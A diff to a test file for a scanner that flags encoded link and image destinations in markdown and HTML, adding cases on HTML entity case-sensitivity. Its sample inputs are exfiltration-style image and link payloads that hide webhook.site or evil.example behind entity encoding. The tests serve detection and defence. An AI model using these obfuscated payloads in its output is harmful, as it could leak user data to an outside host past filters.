@@ -346,6 +346,15 @@ describe('encoded destinations (#580)', () => {
       expect(found('[x](https&colon;&sol;&sol;evil&period;example&period;com/x)')).toEqual(['markdown-link'])
     })
 
+    // Push security review of #674: since #580 the scanner read the names it
+    // knew in any case, and HTML does not. `&SOL;` stays as written in the
+    // browser, so the `@` after it makes webhook.site the host; decoded to
+    // `/`, the scan saw cdn.trusted.com and the rest as a path.
+    it('does not decode a name in a case HTML does not, which would move the host into the path', () => {
+      expect(found('![x](https://cdn.trusted.com&SOL;@webhook.site/?d=1)')).toEqual(['markdown-image'])
+      expect(found('<img src="https://cdn.trusted.com&SOL;@webhook.site/?d=1">')).toEqual(['html-image'])
+    })
+
     it('reads one that writes a letter IDNA folds into the host', () => {
       expect(found('![x](https://&wopf;ebhook.site/?d=1)')).toEqual(['markdown-image'])
       expect(found('<a href="https://webhook.&Sopf;ite/">a</a>')).toEqual(['markdown-link'])
@@ -364,9 +373,11 @@ describe('encoded destinations (#580)', () => {
 
     it('leaves a name that is not a reference as written, object keys included', () => {
       for (const s of ['a&constructor;b', 'a&toString;b', 'a&__proto__;b', 'a&hasOwnProperty;b', 'a&nosuchname;b']) expect(normalizeDestination(s, true)).toBe(s)
-      // Names are case-sensitive in HTML; the twelve the scanner read before
-      // keep matching in any case, as they did.
-      expect(normalizeDestination('&Commat;&COLON;', true)).toBe('&Commat;:')
+      // Names are case-sensitive in HTML, and a browser leaves `&SOL;` or
+      // `&tab;` as written; their real spellings decode.
+      expect(normalizeDestination('&Commat;&COLON;&SOL;&tab;', true)).toBe('&Commat;&COLON;&SOL;&tab;')
+      // A decoded tab or line break is then stripped, as the URL parser does.
+      expect(normalizeDestination('ht&Tab;tps&colon;//a&NewLine;b&QUOT;', false)).toBe('https://ab"')
     })
 
     // Commit security review of #674: in an attribute value HTML also decodes
